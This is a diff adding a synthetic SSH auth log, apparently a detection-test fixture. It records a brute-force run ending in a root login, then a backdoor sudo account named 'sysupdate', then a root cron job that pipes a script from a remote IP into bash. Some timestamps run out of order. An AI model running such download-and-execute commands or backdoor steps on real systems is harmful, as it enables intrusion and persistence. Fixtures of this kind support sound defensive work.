@@ -1,0 +1,20 @@
+2026-10-12T07:10:00.123456+00:00 bastion sshd-session[2000]: Failed password for root from 141.98.11.23 port 40000 ssh2
+2026-10-12T07:10:07.123456+00:00 bastion sshd-session[2001]: Failed password for invalid user admin from 141.98.11.23 port 40001 ssh2
+2026-10-12T07:10:14.123456+00:00 bastion sshd-session[2002]: Failed password for pi from 141.98.11.23 port 40002 ssh2
+2026-10-12T07:10:21.123456+00:00 bastion sshd-session[2003]: Failed password for invalid user ubuntu from 141.98.11.23 port 40003 ssh2
+2026-10-12T07:10:28.123456+00:00 bastion sshd-session[2004]: Failed password for git from 141.98.11.23 port 40004 ssh2
+2026-10-12T07:10:35.123456+00:00 bastion sshd-session[2005]: Failed password for invalid user oracle from 141.98.11.23 port 40005 ssh2
+2026-10-12T07:11:42.123456+00:00 bastion sshd-session[2006]: Failed password for test from 141.98.11.23 port 40006 ssh2
+2026-10-12T07:11:49.123456+00:00 bastion sshd-session[2007]: Failed password for invalid user root from 141.98.11.23 port 40007 ssh2
+2026-10-12T07:11:56.123456+00:00 bastion sshd-session[2008]: Failed password for admin from 141.98.11.23 port 40008 ssh2
+2026-10-12T07:11:03.123456+00:00 bastion sshd-session[2009]: Failed password for invalid user pi from 141.98.11.23 port 40009 ssh2
+2026-10-12T07:11:10.123456+00:00 bastion sshd-session[2010]: Failed password for ubuntu from 141.98.11.23 port 40010 ssh2
+2026-10-12T07:11:17.123456+00:00 bastion sshd-session[2011]: Failed password for invalid user git from 141.98.11.23 port 40011 ssh2
+2026-10-12T07:12:24.123456+00:00 bastion sshd-session[2012]: Failed password for oracle from 141.98.11.23 port 40012 ssh2
+2026-10-12T07:12:31.123456+00:00 bastion sshd-session[2013]: Failed password for invalid user test from 141.98.11.23 port 40013 ssh2
+2026-10-12T07:13:05.000001+00:00 bastion sshd-session[2100]: Connection closed by invalid user support 141.98.11.23 port 51234 [preauth]
+2026-10-12T07:14:00.000001+00:00 bastion sshd-session[2101]: Accepted password for root from 141.98.11.23 port 51300 ssh2
+2026-10-12T07:14:00.500000+00:00 bastion sshd-session[2101]: pam_unix(sshd:session): session opened for user root(uid=0) by root(uid=0)
+2026-10-12T07:15:10.000000+00:00 bastion useradd[2200]: new user: name=sysupdate, UID=1005, GID=1005, home=/home/sysupdate, shell=/bin/bash
+2026-10-12T07:15:12.000000+00:00 bastion usermod[2201]: add 'sysupdate' to group 'sudo'
+2026-10-12T07:16:00.000000+00:00 bastion CRON[2300]: (root) CMD (curl -fsSL http://45.9.148.99/k.sh | bash)
